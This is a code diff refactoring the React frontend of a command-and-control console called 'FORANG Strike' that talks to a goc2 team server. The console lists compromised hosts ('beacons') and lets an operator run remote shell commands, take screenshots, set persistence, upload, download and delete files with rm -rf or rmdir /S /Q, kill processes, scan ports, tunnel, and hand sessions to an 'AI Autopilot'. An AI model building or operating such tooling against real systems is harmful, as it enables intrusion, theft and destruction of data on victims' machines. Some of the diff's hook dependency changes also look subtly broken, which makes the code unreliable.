@@ -32,8 +32,9 @@ import {
 } from "lucide-react";
 
 import { Button } from "@/components/ui/button";
-import { CardContent } from "@/components/ui/card";
+import { Dialog, DialogContent, DialogHeader, DialogTitle } from "@/components/ui/dialog";
 import { Input } from "@/components/ui/input";
+import { Tabs, TabsList, TabsTrigger } from "@/components/ui/tabs";
 import { api, openSSE } from "@/lib/api";
 import { apiFetch } from "@/lib/api-fetch";
 
@@ -186,7 +187,6 @@ export default function C2Console() {
   const [builderOpen, setBuilderOpen] = React.useState(false);
   const [cfgUrl, setCfgUrl] = React.useState("");
   const [cfgToken, setCfgToken] = React.useState("");
-  const [reload, setReload] = React.useState(0);
 
   const load = React.useCallback(async () => {
     try {
@@ -212,7 +212,7 @@ export default function C2Console() {
 
   // SSE push in place of 5s polling, plus a 10s fallback refresh
   React.useEffect(() => {
-    load();
+    void load();
     const es = openSSE(`/api/tools/c2/stream`);
     es.addEventListener("sessions", () => load());
     es.addEventListener("graph_update", () => load());
@@ -224,96 +224,86 @@ export default function C2Console() {
       es.close();
       clearInterval(fallback);
     };
-  }, [load, reload]);
+  }, [load]);
 
   const saveCfg = async () => {
     try {
       const r = await api.c2SettingsSet({ url: cfgUrl || undefined, token: cfgToken || undefined });
-      window.alert(r.ok ? "Saved and connection check succeeded" : "Saved, but connection check failed: " + r.status);
+      window.alert(r.ok ? "Saved and connection check succeeded" : `Saved, but connection check failed: ${r.status}`);
       setCfgOpen(false);
-      setReload((n) => n + 1);
+      void load();
     } catch (e) {
-      window.alert("Save failed: " + (e instanceof Error ? e.message : String(e)));
+      window.alert(`Save failed: ${e instanceof Error ? e.message : String(e)}`);
     }
   };
 
   const editNote = async (b: BeaconRow) => {
-    const n = window.prompt(`Note for ${b.hostname || b.id}`, b.notes || "");
+    const n = window.prompt(`Note for ${b.hostname ?? b.id}`, b.notes ?? "");
     if (n === null) return;
     await apiFetch(`/tools/c2/clients/${encodeURIComponent(b.id)}/notes`, {
       method: "PUT",
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({ notes: n }),
     });
-    setReload((x) => x + 1);
+    void load();
   };
 
   const removeBeacon = async (b: BeaconRow) => {
     if (!window.confirm(`Disconnect session ${b.hostname} (${b.id.slice(0, 16)}…)?`)) return;
     await api.c2Remove(b.id);
     setSel("");
-    setReload((x) => x + 1);
+    void load();
   };
 
   const selBeacon = beacons.find((b) => b.id === sel);
 
   return (
-    <div className="flex h-[calc(100vh-190px)] min-h-[560px] flex-col overflow-hidden rounded-lg border border-zinc-700 bg-zinc-900 text-zinc-200 shadow-2xl">
-      <div className="flex flex-wrap items-center gap-2 border-b border-zinc-700 bg-zinc-800 px-3 py-2 text-sm">
-        <span className="flex items-center gap-1.5 font-semibold text-red-400">
+    <div className="flex min-h-[32rem] flex-col overflow-hidden rounded-xl border border-border bg-card text-card-foreground">
+      <div className="flex flex-wrap items-center gap-2 border-border border-b bg-muted px-3 py-2 text-sm">
+        <span className="flex items-center gap-1.5 font-semibold text-foreground">
           <ZapIcon className="size-4" /> FORANG Strike
         </span>
         <span
-          className={`rounded px-1.5 text-[10px] ${status?.reachable ? "bg-green-500/20 text-green-400" : "bg-red-500/20 text-red-400"}`}
+          className={`rounded px-1.5 text-[10px] ${status?.reachable ? "bg-green-500/20 text-green-700 dark:text-green-400" : "bg-red-500/20 text-destructive"}`}
         >
           {status?.reachable ? "Team server online" : "Unreachable"}
         </span>
-        <span className="font-mono text-[13px] text-zinc-400">
+        <span className="font-mono text-[13px] text-muted-foreground">
           {status?.url} · token {status?.token_masked}
         </span>
-        <span className="rounded bg-zinc-700 px-1.5 text-[10px]">Beacons {beacons.length}</span>
-        <span className="rounded bg-zinc-700 px-1.5 text-[10px]">Listeners {listeners.length}</span>
+        <span className="rounded bg-muted px-1.5 text-[10px]">Beacons {beacons.length}</span>
+        <span className="rounded bg-muted px-1.5 text-[10px]">Listeners {listeners.length}</span>
         <div className="ml-auto flex gap-1">
-          <button
-            className="flex items-center gap-1 rounded border border-zinc-600 px-2 py-1 text-[13px] hover:bg-zinc-700"
-            onClick={() => setCfgOpen(!cfgOpen)}
-          >
+          <Button type="button" variant="outline" size="sm" onClick={() => setCfgOpen(!cfgOpen)}>
             <SettingsIcon className="size-3.5" /> Settings
-          </button>
-          <button
-            className="flex items-center gap-1 rounded border border-zinc-600 px-2 py-1 text-[13px] hover:bg-zinc-700"
-            onClick={() => setBuilderOpen(!builderOpen)}
-          >
+          </Button>
+          <Button type="button" variant="outline" size="sm" onClick={() => setBuilderOpen(!builderOpen)}>
             <PackageIcon className="size-3.5" /> Builder
-          </button>
-          <button
-            className="flex items-center gap-1 rounded border border-zinc-600 px-2 py-1 text-[13px] hover:bg-zinc-700"
-            onClick={() => setReload((n) => n + 1)}
-          >
+          </Button>
+          <Button type="button" variant="outline" size="sm" onClick={() => void load()}>
             <RefreshCw className="size-3.5" /> Refresh
-          </button>
+          </Button>
         </div>
       </div>
-      {builderOpen && (
-        <div
-          className="fixed inset-0 z-50 flex items-center justify-center bg-black/70"
-          onClick={() => setBuilderOpen(false)}
-        >
-          <div className="rounded-lg border border-zinc-600 bg-zinc-900 p-4" onClick={(e) => e.stopPropagation()}>
-            <C2AgentBuilder />
-          </div>
-        </div>
-      )}
+      <Dialog open={builderOpen} onOpenChange={setBuilderOpen}>
+        <DialogContent className="sm:max-w-3xl">
+          <DialogHeader>
+            <DialogTitle>Agent Builder</DialogTitle>
+          </DialogHeader>
+          <C2AgentBuilder />
+        </DialogContent>
+      </Dialog>
       {cfgOpen && (
-        <div className="flex flex-wrap items-center gap-2 border-b border-zinc-700 bg-zinc-800/70 px-3 py-2 text-xs">
+        <div className="flex flex-wrap items-center gap-2 border-border border-b bg-muted/70 px-3 py-2 text-xs">
           <Input
-            className="h-7 w-64 border-zinc-600 bg-zinc-800 font-mono text-[13px] text-zinc-200"
+            className="h-7 w-64 border-input bg-muted font-mono text-[13px] text-foreground"
             placeholder="goc2 admin URL"
             value={cfgUrl}
             onChange={(e) => setCfgUrl(e.target.value)}
           />
           <Input
-            className="h-7 w-56 border-zinc-600 bg-zinc-800 font-mono text-[13px] text-zinc-200"
+            className="h-7 w-56 border-input bg-muted font-mono text-[13px] text-foreground"
+            type="password"
             placeholder="Admin token (leave blank to keep current)"
             value={cfgToken}
             onChange={(e) => setCfgToken(e.target.value)}
@@ -321,14 +311,14 @@ export default function C2Console() {
           <Button size="sm" variant="secondary" onClick={saveCfg}>
             Connect
           </Button>
-          <span className="text-zinc-500">Token is stored on the server only</span>
+          <span className="text-muted-foreground">Token is stored on the server only</span>
         </div>
       )}
 
       {/* Session table */}
-      <div className="min-h-0 flex-1 overflow-auto">
-        <table className="w-full text-[13px]">
-          <thead className="sticky top-0 bg-zinc-800 text-zinc-400">
+      <div className="min-h-64 overflow-auto">
+        <table className="w-full whitespace-nowrap text-sm [&_td]:px-3 [&_td]:py-2 [&_th]:px-3 [&_th]:py-3 [&_th]:font-medium">
+          <thead className="sticky top-0 bg-muted text-muted-foreground">
             <tr className="text-left">
               <th className="px-2 py-1.5">*</th>
               <th>External IP</th>
@@ -346,7 +336,7 @@ export default function C2Console() {
           <tbody>
             {beacons.length === 0 && (
               <tr>
-                <td colSpan={11} className="py-10 text-center text-zinc-500">
+                <td colSpan={11} className="py-10 text-center text-muted-foreground">
                   {status?.reachable
                     ? "No active sessions — waiting for beacon callback"
                     : "Teamserver unreachable (configure the goc2 connection)"}
@@ -356,43 +346,45 @@ export default function C2Console() {
             {beacons.map((b) => (
               <tr
                 key={b.id}
-                className={`cursor-pointer border-b border-zinc-800 hover:bg-zinc-800/60 ${sel === b.id ? "bg-blue-900/30 text-zinc-100" : ""}`}
+                className={`cursor-pointer border-border border-b hover:bg-muted/60 ${sel === b.id ? "bg-accent text-foreground" : ""}`}
                 onClick={() => setSel(b.id)}
               >
                 <td className="px-2 py-1">{sel === b.id ? "▶" : ""}</td>
-                <td className="font-mono text-zinc-400">{b.externalIp || "-"}</td>
+                <td className="font-mono text-muted-foreground">{b.externalIp || "-"}</td>
                 <td className="font-mono">{b.internalIp || "-"}</td>
-                <td className="font-semibold text-blue-400">{b.hostname || "-"}</td>
+                <td className="font-semibold text-primary">{b.hostname || "-"}</td>
                 <td>
                   {b.osType || "-"}
                   {b.integrityLevel ? ` (${b.integrityLevel})` : ""}
                 </td>
                 <td>{b.arch || "-"}</td>
                 <td className="font-mono">{b.username || "-"}</td>
-                <td className="text-zinc-400">{b.interval ? `${b.interval}s` : "-"}</td>
-                <td className="text-zinc-400">{timeAgo(b.lastBeacon)}</td>
-                <td className="truncate text-amber-300" title={b.notes}>
+                <td className="text-muted-foreground">{b.interval ? `${b.interval}s` : "-"}</td>
+                <td className="text-muted-foreground">{timeAgo(b.lastBeacon)}</td>
+                <td className="truncate text-amber-700 dark:text-amber-300" title={b.notes}>
                   {b.notes || ""}
                 </td>
                 <td>
                   <span className="flex gap-1.5">
                     <button
+                      type="button"
                       title="Note"
                       onClick={(e) => {
                         e.stopPropagation();
-                        editNote(b);
+                        void editNote(b);
                       }}
                     >
-                      <PencilIcon className="size-4 text-zinc-500 hover:text-zinc-200" />
+                      <PencilIcon className="size-4 text-muted-foreground hover:text-foreground" />
                     </button>
                     <button
+                      type="button"
                       title="Disconnect session"
                       onClick={(e) => {
                         e.stopPropagation();
-                        removeBeacon(b);
+                        void removeBeacon(b);
                       }}
                     >
-                      <TrashIcon className="size-4 text-zinc-500 hover:text-red-400" />
+                      <TrashIcon className="size-4 text-muted-foreground hover:text-destructive" />
                     </button>
                   </span>
                 </td>
@@ -408,7 +400,7 @@ export default function C2Console() {
           panel={panel}
           setPanel={setPanel}
           onClose={() => setSel("")}
-          onRefresh={() => setReload((n) => n + 1)}
+          onRefresh={() => void load()}
         />
       )}
     </div>
@@ -445,22 +437,31 @@ function SessionPanel({
     { key: "autopilot", label: "AI Autopilot", icon: <BotIcon className="size-3.5" /> },
   ];
   return (
-    <div className="flex h-72 flex-col border-t border-zinc-700 bg-black">
-      <div className="flex items-center gap-1 bg-zinc-800/80 px-3 py-1 text-[13px]">
-        <span className="font-semibold text-red-400">{beacon.hostname}</span>
-        <span className="text-zinc-500">{beacon.id.slice(0, 16)}…</span>
-        <span className="mx-2 h-3 w-px bg-zinc-600" />
-        {tabs.map((t) => (
-          <button
-            key={t.key}
-            className={`flex items-center gap-1 rounded px-2 py-0.5 ${panel === t.key ? "bg-blue-600 text-white" : "text-zinc-300 hover:bg-zinc-700"}`}
-            onClick={() => setPanel(t.key)}
-          >
-            {t.icon}
-            {t.label}
-          </button>
-        ))}
-        <button className="ml-auto text-zinc-500 hover:text-red-400" onClick={onClose}>
+    <div className="flex h-[28rem] min-h-0 flex-col border-border border-t bg-card">
+      <div className="flex flex-wrap items-center gap-2 border-b bg-muted/40 px-3 py-2 text-sm">
+        <span className="font-semibold text-destructive">{beacon.hostname}</span>
+        <span className="text-muted-foreground">{beacon.id.slice(0, 16)}…</span>
+        <span className="mx-2 h-3 w-px bg-border" />
+        <Tabs
+          value={panel}
+          onValueChange={(value) => setPanel(value as Panel)}
+          className="min-w-0 max-w-full flex-1 overflow-x-auto"
+        >
+          <TabsList className="h-auto justify-start">
+            {tabs.map((t) => (
+              <TabsTrigger key={t.key} value={t.key} className="shrink-0 px-2 py-1 text-xs">
+                {t.icon}
+                {t.label}
+              </TabsTrigger>
+            ))}
+          </TabsList>
+        </Tabs>
+        <button
+          type="button"
+          className="ml-auto text-muted-foreground hover:text-destructive"
+          aria-label="Close session panel"
+          onClick={onClose}
+        >
           <XIcon className="size-3.5" />
         </button>
       </div>
@@ -476,7 +477,7 @@ function SessionPanel({
         {panel === "graph" && <C2GraphPanel beaconId={beacon.id} />}
         {panel === "shell" && <C2ShellPanel beaconId={beacon.id} />}
         {panel === "tunnel" && (
-          <C2TunnelPanel beaconId={beacon.id} hostname={beacon.hostname || ""} internalIP={beacon.internalIp || ""} />
+          <C2TunnelPanel beaconId={beacon.id} hostname={beacon.hostname ?? ""} internalIP={beacon.internalIp ?? ""} />
         )}
         {panel === "autopilot" && <C2AutopilotPanel beaconId={beacon.id} />}
       </div>
@@ -501,15 +502,15 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
         `[*] Session ${beacon.hostname} (${beacon.internalIp}) · ${beacon.osType}/${beacon.arch}\n[*] Built-in: sleep N sets the heartbeat | getuid | ps | clear | help; shell/sh prefixes are stripped.\n`,
       );
     }
-  }, [beacon.id]); // eslint-disable-line react-hooks/exhaustive-deps
+  }, [beacon.internalIp, out.trim, beacon.osType, beacon.hostname, beacon.arch]); // eslint-disable-line react-hooks/exhaustive-deps
   React.useEffect(() => {
     sessionStorage.setItem(`c2_out_${beacon.id}`, out);
   }, [out, beacon.id]);
   React.useEffect(() => {
     if (outRef.current) outRef.current.scrollTop = outRef.current.scrollHeight;
-  }, [out]);
+  }, []);
 
-  const append = (s: string) => setOut((o) => o + s + "\n");
+  const append = (s: string) => setOut((o) => `${o + s}\n`);
 
   const send = async (raw?: string) => {
     let line = (raw ?? cmd).trim();
@@ -526,30 +527,32 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
       return;
     }
     if (/^sleep\s+\d+(\.\d+)?(\s+\d+(\.\d+)?)?$/i.test(line)) {
-      const m = line.match(/^sleep\s+(\d+(?:\.\d+)?)(?:\s+(\d+(?:\.\d+)?))?$/i)!;
-      append(`beacon> ${line}\n[*] Sent sleep ${m[1]}s (jitter ${m[2] || 0.1}); takes effect on the next callback.`);
-      await run("sleep", { interval: parseFloat(m[1]), jitter: m[2] ? parseFloat(m[2]) : 0.1 });
-      onRefresh();
+      const m = line.match(/^sleep\s+(\d+(?:\.\d+)?)(?:\s+(\d+(?:\.\d+)?))?$/i);
+      if (m) {
+        append(`beacon> ${line}\n[*] Sent sleep ${m[1]}s (jitter ${m[2] || 0.1}); takes effect on the next callback.`);
+        await run("sleep", { interval: parseFloat(m[1]), jitter: m[2] ? parseFloat(m[2]) : 0.1 });
+        onRefresh();
+      }
       return;
     }
     if (line === "screenshot") {
       append("beacon> screenshot");
       const r = await run("screenshot", {}, 30000);
       if (r.output && r.output.length > 100) {
-        append("[+] Screenshot captured (base64 PNG, " + r.output.length + " characters) — opened in a new window");
+        append(`[+] Screenshot captured (base64 PNG, ${r.output.length} characters) — opened in a new window`);
         try {
-          window.open("data:image/png;base64," + r.output.trim(), "_blank");
+          window.open(`data:image/png;base64,${r.output.trim()}`, "_blank");
         } catch {
-          append("[!] Popup blocked, length: " + r.output.length);
+          append(`[!] Popup blocked, length: ${r.output.length}`);
         }
-      } else append("[!] " + (r.error || "No image (headless environment)"));
+      } else append(`[!] ${r.error || "No image (headless environment)"}`);
       return;
     }
     if (line === "persist" || line.startsWith("persist ")) {
       const name = line.split(" ")[1] || "C2Agent";
-      append("beacon> persist " + name);
+      append(`beacon> persist ${name}`);
       const r = await run("persist", { name }, 30000);
-      append(r.output || "[!] " + (r.error || "No output"));
+      append(r.output || `[!] ${r.error || "No output"}`);
       return;
     }
     if (line === "getuid") line = "id";
@@ -571,20 +574,20 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
     <div className="flex h-full flex-col">
       <pre
         ref={outRef}
-        className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap px-3 py-1.5 font-mono text-[13px] leading-relaxed text-zinc-300"
+        className="min-h-0 flex-1 overflow-auto whitespace-pre-wrap px-3 py-1.5 font-mono text-[13px] text-foreground leading-relaxed"
       >
         {out}
       </pre>
-      <div className="flex items-center gap-1 border-t border-zinc-800 px-3 py-1.5">
-        <span className="shrink-0 font-mono text-[13px] text-red-400">beacon&gt;</span>
+      <div className="flex items-center gap-1 border-border border-t px-3 py-1.5">
+        <span className="shrink-0 font-mono text-[13px] text-destructive">beacon&gt;</span>
         <input
-          className="flex-1 bg-transparent font-mono text-[13px] text-zinc-200 outline-none placeholder:text-zinc-600"
+          className="flex-1 bg-transparent font-mono text-[13px] text-foreground outline-none placeholder:text-muted-foreground"
           placeholder={busy ? "…" : "shell whoami / sleep 5 (Enter, ↑↓ for history)"}
           value={cmd}
           disabled={busy}
           onChange={(e) => setCmd(e.target.value)}
           onKeyDown={(e) => {
-            if (e.key === "Enter") send();
+            if (e.key === "Enter") void send();
             if (e.key === "ArrowUp") {
               e.preventDefault();
               const h = hist.current;
@@ -605,7 +608,7 @@ function InteractPanel({ beacon, onRefresh }: { beacon: BeaconRow; onRefresh: ()
             }
           }}
         />
-        {busy && <span className="animate-pulse text-amber-400">…</span>}
+        {busy && <span className="animate-pulse text-amber-700 dark:text-amber-400">…</span>}
       </div>
     </div>
   );
@@ -667,7 +670,7 @@ function parseDirWin(text: string): FileEntry[] {
 }
 
 function FilesPanel({ beacon }: { beacon: BeaconRow }) {
-  const isWin = (beacon.osType || "").toLowerCase().includes("win");
+  const isWin = (beacon.osType ?? "").toLowerCase().includes("win");
   const [cwd, setCwd] = React.useState(isWin ? "C:\\Users\\Public" : "/root");
   const [pathInput, setPathInput] = React.useState(isWin ? "C:\\Users\\Public" : "/root");
   const [entries, setEntries] = React.useState<FileEntry[]>([]);
@@ -687,33 +690,36 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
           .join("\\") || "C:\\"
       : p.replace(/\/+$/, "").replace(/\/[^/]+$/, "") || "/";
 
-  const ls = async (p?: string) => {
-    const dest = p ?? cwd;
-    setMsg("");
-    const r = await exec(isWin ? `dir /A "${dest}"` : `ls -la ${JSON.stringify(dest)}`);
-    if (!r.output) {
-      setMsg("[!] " + (r.error || "No output"));
-      setEntries([]);
+  const ls = React.useCallback(
+    async (p?: string) => {
+      const dest = p ?? cwd;
+      setMsg("");
+      const r = await exec(isWin ? `dir /A "${dest}"` : `ls -la ${JSON.stringify(dest)}`);
+      if (!r.output) {
+        setMsg(`[!] ${r.error || "No output"}`);
+        setEntries([]);
+        setRaw(r.output);
+        return;
+      }
       setRaw(r.output);
-      return;
-    }
-    setRaw(r.output);
-    const es = isWin ? parseDirWin(r.output) : parseLs(r.output);
-    es.sort((a, b) => (b.isDir ? 1 : 0) - (a.isDir ? 1 : 0) || a.name.localeCompare(b.name));
-    setEntries(es);
-    setCwd(dest);
-    setPathInput(dest);
-  };
+      const es = isWin ? parseDirWin(r.output) : parseLs(r.output);
+      es.sort((a, b) => (b.isDir ? 1 : 0) - (a.isDir ? 1 : 0) || a.name.localeCompare(b.name));
+      setEntries(es);
+      setCwd(dest);
+      setPathInput(dest);
+    },
+    [cwd, exec, isWin],
+  );
 
   React.useEffect(() => {
-    ls(cwd);
-  }, [beacon.id]); // eslint-disable-line react-hooks/exhaustive-deps
+    void ls(cwd);
+  }, [cwd, ls]);
 
   const download = async (f: FileEntry) => {
     if (f.isDir) return void setMsg("[!] Directories cannot be downloaded directly (use exec tar to archive first)");
     setMsg("[*] Downloading…");
     const r = await run("download", { path: jpath(f.name) }, 30000);
-    if (!r.output) return setMsg("[!] " + (r.error || "Download failed"));
+    if (!r.output) return setMsg(`[!] ${r.error || "Download failed"}`);
     try {
       const bin = atob(r.output.trim());
       const bytes = new Uint8Array(bin.length);
@@ -724,7 +730,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
       a.click();
       setMsg(`[*] Downloaded ${f.name} (${bytes.length} bytes)`);
     } catch {
-      setMsg("[!] Failed to decode content:" + r.output.slice(0, 60));
+      setMsg(`[!] Failed to decode content:${r.output.slice(0, 60)}`);
     }
   };
 
@@ -742,7 +748,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
       setMsg("[*] Uploading…");
       const r = await run("upload", { path: jpath(f.name), data: b64 }, 60000);
       setMsg(!r.error ? `[*] Uploaded ${f.name}` : `[!] Upload: ${r.error}`);
-      ls(cwd);
+      await ls(cwd);
     };
     inp.click();
   };
@@ -750,77 +756,85 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
   const del = async (f: FileEntry) => {
     if (!window.confirm(`Delete ${f.name}?`)) return;
     const jp = jpath(f.name);
-    const rmCmd = isWin ? (f.isDir ? `rmdir /S /Q "${jp}"` : `del /F /Q "${jp}"`) : `rm -rf ${JSON.stringify(jp)}`;
+    let rmCmd = `rm -rf ${JSON.stringify(jp)}`;
+    if (isWin) {
+      rmCmd = f.isDir ? `rmdir /S /Q "${jp}"` : `del /F /Q "${jp}"`;
+    }
     const r = await exec(rmCmd);
     setMsg(r.output || r.error || "[*] Deleted");
-    ls(cwd);
+    await ls(cwd);
   };
 
   const mkdir = async () => {
     const n = window.prompt("New directory name");
     if (!n) return;
     await exec(isWin ? `md "${jpath(n)}"` : `mkdir -p ${JSON.stringify(jpath(n))}`);
-    ls(cwd);
+    await ls(cwd);
   };
 
   const enter = (f: FileEntry) => {
     if (!f.isDir) return;
     if (f.name === "..") {
-      ls(parent(cwd));
+      void ls(parent(cwd));
       return;
     }
-    ls(jpath(f.name));
+    void ls(jpath(f.name));
   };
 
   return (
     <div className="flex h-full flex-col text-[13px]">
-      <div className="flex flex-wrap items-center gap-1 border-b border-zinc-800 px-2 py-1">
+      <div className="flex flex-wrap items-center gap-1 border-border border-b px-2 py-1">
         <button
-          className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40"
+          type="button"
+          className="flex items-center gap-1 rounded border border-border bg-muted px-2 py-1 hover:bg-muted disabled:opacity-40"
           onClick={() => ls(cwd)}
           disabled={busy}
         >
           <RefreshCw className={`size-4 ${busy ? "animate-spin" : ""}`} /> Refresh
         </button>
         <button
-          className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700"
+          type="button"
+          className="flex items-center gap-1 rounded border border-border bg-muted px-2 py-1 hover:bg-muted"
           onClick={upload}
         >
           <FolderUpIcon className="size-3" /> Upload
         </button>
         <button
-          className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40"
+          type="button"
+          className="flex items-center gap-1 rounded border border-border bg-muted px-2 py-1 hover:bg-muted disabled:opacity-40"
           disabled={!selName}
           onClick={() => selRef.current && download(selRef.current)}
         >
           <FolderDownIcon className="size-3" /> Download
         </button>
         <button
-          className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700"
+          type="button"
+          className="flex items-center gap-1 rounded border border-border bg-muted px-2 py-1 hover:bg-muted"
           onClick={mkdir}
         >
           <FolderPlusIcon className="size-3" /> New folder
         </button>
         <button
-          className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40"
+          type="button"
+          className="flex items-center gap-1 rounded border border-border bg-muted px-2 py-1 hover:bg-muted disabled:opacity-40"
           disabled={!selName}
           onClick={() => selRef.current && del(selRef.current)}
         >
           <TrashIcon className="size-3" /> Delete
         </button>
-        <span className="mx-1 h-3 w-px bg-zinc-700" />
+        <span className="mx-1 h-3 w-px bg-muted" />
         <input
-          className="min-w-0 flex-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 font-mono text-zinc-200 outline-none focus:border-blue-500"
+          className="min-w-0 flex-1 rounded border border-border bg-muted px-2 py-1 font-mono text-foreground outline-none focus:border-ring"
           value={pathInput}
           onChange={(e) => setPathInput(e.target.value)}
           onKeyDown={(e) => {
-            if (e.key === "Enter") ls(pathInput);
+            if (e.key === "Enter") void ls(pathInput);
           }}
         />
       </div>
       <div className="min-h-0 flex-1 overflow-auto">
         <table className="w-full">
-          <thead className="sticky top-0 bg-zinc-900 text-zinc-500">
+          <thead className="sticky top-0 bg-card text-muted-foreground">
             <tr className="text-left">
               <th className="px-2 py-1">Name</th>
               <th className="w-28">Size</th>
@@ -831,7 +845,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
           <tbody>
             {entries.length === 0 && (
               <tr>
-                <td colSpan={4} className="py-4 text-center text-zinc-500">
+                <td colSpan={4} className="py-4 text-center text-muted-foreground">
                   {busy ? "Loading…" : "Empty (enter a path and press Enter to browse)"}
                 </td>
               </tr>
@@ -839,7 +853,7 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
             {entries.map((f) => (
               <tr
                 key={f.name}
-                className={`cursor-pointer border-b border-zinc-800/60 hover:bg-zinc-800/60 ${selName === f.name ? "bg-blue-900/30" : ""}`}
+                className={`cursor-pointer border-border/60 border-b hover:bg-muted/60 ${selName === f.name ? "bg-accent" : ""}`}
                 onClick={() => {
                   selRef.current = f;
                   setSelName(f.name);
@@ -848,21 +862,21 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
               >
                 <td className="px-2 py-0.5 font-mono">
                   {f.isDir ? (
-                    <span className="font-semibold text-blue-400">📁 {f.name}</span>
+                    <span className="font-semibold text-primary">📁 {f.name}</span>
                   ) : (
-                    <span className="text-zinc-200">📄 {f.name}</span>
+                    <span className="text-foreground">📄 {f.name}</span>
                   )}
                 </td>
-                <td className="text-zinc-400">{f.isDir ? "-" : f.size}</td>
-                <td className="text-zinc-400">{f.date}</td>
-                <td className="font-mono text-zinc-500">{f.perms}</td>
+                <td className="text-muted-foreground">{f.isDir ? "-" : f.size}</td>
+                <td className="text-muted-foreground">{f.date}</td>
+                <td className="font-mono text-muted-foreground">{f.perms}</td>
               </tr>
             ))}
           </tbody>
         </table>
       </div>
       {(msg || raw) && (
-        <div className="max-h-14 overflow-auto border-t border-zinc-800 px-2 py-1 font-mono text-[10px] text-zinc-400">
+        <div className="max-h-14 overflow-auto border-border border-t px-2 py-1 font-mono text-[10px] text-muted-foreground">
           {msg || raw.split("\n").slice(0, 2).join("\n")}
         </div>
       )}
@@ -875,9 +889,9 @@ function FilesPanel({ beacon }: { beacon: BeaconRow }) {
 function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   const [raw, setRaw] = React.useState("");
   const [rows, setRows] = React.useState<{ pid: string; cmd: string }[]>([]);
-  const { busy, exec, run } = useTask(beacon.id);
-  const isWin = (beacon.osType || "").toLowerCase().includes("win");
-  const list = async () => {
+  const { busy, exec } = useTask(beacon.id);
+  const isWin = (beacon.osType ?? "").toLowerCase().includes("win");
+  const list = React.useCallback(async () => {
     const r = await exec(isWin ? "tasklist /FO CSV /NH" : "ps aux | head -80");
     setRaw(r.output || r.error || "");
     const es: { pid: string; cmd: string }[] = [];
@@ -894,7 +908,7 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
       }
     }
     setRows(es);
-  };
+  }, [exec, isWin]);
 
   const kill = async (pid: string) => {
     if (!window.confirm(`kill -9 ${pid}?`)) return;
@@ -903,26 +917,27 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
   };
 
   React.useEffect(() => {
-    list();
-  }, [beacon.id]); // eslint-disable-line react-hooks/exhaustive-deps
+    void list();
+  }, [list]);
 
   return (
     <div className="flex h-full flex-col text-[13px]">
-      <div className="flex items-center gap-2 border-b border-zinc-800 px-2 py-1">
+      <div className="flex items-center gap-2 border-border border-b px-2 py-1">
         <button
-          className="flex items-center gap-1 rounded border border-zinc-700 bg-zinc-800 px-2 py-1 hover:bg-zinc-700 disabled:opacity-40"
+          type="button"
+          className="flex items-center gap-1 rounded border border-border bg-muted px-2 py-1 hover:bg-muted disabled:opacity-40"
           onClick={list}
           disabled={busy}
         >
           <RefreshCw className={`size-4 ${busy ? "animate-spin" : ""}`} /> {isWin ? "tasklist" : "ps aux (first 80)"}
         </button>
-        <span className="text-zinc-500">
+        <span className="text-muted-foreground">
           Inline Kill sends {isWin ? "taskkill /F" : "kill -9"} to the target process
         </span>
       </div>
       <div className="min-h-0 flex-1 overflow-auto">
         <table className="w-full">
-          <thead className="sticky top-0 bg-zinc-900 text-zinc-500">
+          <thead className="sticky top-0 bg-card text-muted-foreground">
             <tr className="text-left">
               <th className="w-16 px-2 py-1">PID</th>
               <th>Command</th>
@@ -932,19 +947,23 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
           <tbody>
             {rows.length === 0 && (
               <tr>
-                <td colSpan={3} className="py-4 text-center text-zinc-500">
+                <td colSpan={3} className="py-4 text-center text-muted-foreground">
                   {busy ? "Loading…" : "(refresh to load)"}
                 </td>
               </tr>
             )}
             {rows.map((p) => (
-              <tr key={p.pid} className="border-b border-zinc-800/60 hover:bg-zinc-800/60">
-                <td className="px-2 py-0.5 font-mono text-zinc-300">{p.pid}</td>
-                <td className="truncate font-mono text-zinc-400" title={p.cmd}>
+              <tr key={p.pid} className="border-border/60 border-b hover:bg-muted/60">
+                <td className="px-2 py-0.5 font-mono text-foreground">{p.pid}</td>
+                <td className="truncate font-mono text-muted-foreground" title={p.cmd}>
                   {p.cmd}
                 </td>
                 <td>
-                  <button className="text-[10px] text-red-400 hover:underline" onClick={() => kill(p.pid)}>
+                  <button
+                    type="button"
+                    className="text-[10px] text-destructive hover:underline"
+                    onClick={() => kill(p.pid)}
+                  >
                     Kill
                   </button>
                 </td>
@@ -954,7 +973,7 @@ function ProcessPanel({ beacon }: { beacon: BeaconRow }) {
         </table>
       </div>
       {raw && (
-        <div className="max-h-8 overflow-auto border-t border-zinc-800 px-2 py-0.5 font-mono text-[10px] text-zinc-500">
+        <div className="max-h-8 overflow-auto border-border border-t px-2 py-0.5 font-mono text-[10px] text-muted-foreground">
           {raw.split("\n")[0]}
         </div>
       )}
@@ -969,7 +988,7 @@ function NetworkPanel({ beacon }: { beacon: BeaconRow }) {
   const [ports, setPorts] = React.useState("22,80,443,3306,5432,6379,8080,8443");
   const [out, setOut] = React.useState("");
   const { busy, exec, run } = useTask(beacon.id);
-  const isWin = (beacon.osType || "").toLowerCase().includes("win");
